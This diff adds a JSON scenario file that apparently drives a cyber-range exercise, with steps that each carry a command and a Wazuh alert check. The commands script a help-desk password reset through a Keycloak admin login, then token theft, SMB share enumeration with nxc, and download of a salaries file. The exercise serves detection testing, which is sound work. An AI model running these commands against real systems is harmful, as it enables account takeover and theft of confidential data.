@@ -1,0 +1,73 @@
+{
+  "steps": [
+    {
+      "title": "The attacker does not know the password yet",
+      "on_node": "operator",
+      "command": "curl -s -m 30 http://10.83.30.20:8080/realms/labforge/protocol/openid-connect/token -d grant_type=password -d client_id=portal -d username=mia.hart --data-urlencode 'password=Reset-2026-Now' | tee /tmp/before.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "operator",
+        "command": "grep -q invalid_grant /tmp/before.txt"
+      }
+    },
+    {
+      "title": "The help desk believes the caller and resets the password in the staff portal",
+      "on_node": "idp",
+      "command": "K=/opt/keycloak/bin/kcadm.sh; $K config credentials --config /tmp/desk.config --server http://127.0.0.1:8080 --realm master --user admin --password 'LabForge!2026' && $K set-password --config /tmp/desk.config -r labforge --username mia.hart --new-password 'Reset-2026-Now'; rc=$?; rm -f /tmp/desk.config; exit $rc",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100253\"' | grep -q ."
+      }
+    },
+    {
+      "title": "The domain has the new password too, and Wazuh recorded the reset there",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100250\"' | grep -q mia.hart "
+      }
+    },
+    {
+      "title": "The attacker logs in to the staff portal as mia.hart",
+      "on_node": "operator",
+      "command": "curl -s -m 30 http://10.83.30.20:8080/realms/labforge/protocol/openid-connect/token -d grant_type=password -d client_id=portal -d username=mia.hart --data-urlencode 'password=Reset-2026-Now' > /tmp/token.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "operator",
+        "command": "grep -q access_token /tmp/token.txt"
+      }
+    },
+    {
+      "title": "Wazuh shows that login",
+      "verify": {
+        "kind": "exec",
+        "on_node": "siem",
+        "command": "tail -c 60000000 /var/ossec/logs/alerts/alerts.json | grep '\"id\":\"100251\"' | grep -q mia.hart "
+      }
+    },
+    {
+      "title": "The same password opens the Windows domain",
+      "on_node": "operator",
+      "command": "nxc smb 10.83.30.21 -d labforge.local -u mia.hart -p 'Reset-2026-Now' --shares | tee /tmp/shares.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "operator",
+        "command": "grep -F '[+]' /tmp/shares.txt | grep -q mia.hart && grep -q 'Finance.*READ' /tmp/shares.txt"
+      }
+    },
+    {
+      "title": "The attacker reads the salaries",
+      "on_node": "operator",
+      "command": "rm -f /tmp/salaries.csv; smbclient //10.83.30.21/Finance -U 'LABFORGE/mia.hart%Reset-2026-Now' -c 'get salaries.csv /tmp/salaries.csv'",
+      "verify": {
+        "kind": "exec",
+        "on_node": "operator",
+        "command": "grep -q 'Mia Hart' /tmp/salaries.csv"
+      }
+    }
+  ],
+  "break": {
+    "stop": "idp"
+  }
+}
